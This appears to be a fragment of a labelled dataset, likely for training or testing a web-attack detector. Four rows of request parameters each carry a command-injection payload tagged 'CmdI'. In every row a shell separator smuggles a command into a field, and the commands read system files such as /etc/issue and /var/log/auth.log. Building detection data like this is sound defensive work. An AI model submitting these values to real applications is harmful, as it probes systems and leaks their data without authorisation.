+"{""query_params"":{""q"":""%3B%20tail%20%2Fproc%2Fversion""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""& more /etc/issue""}}",CmdI
+"{""query_params"":{""file"":""1&&head /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""file.txt%7C%7C+tail+-n+5+%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
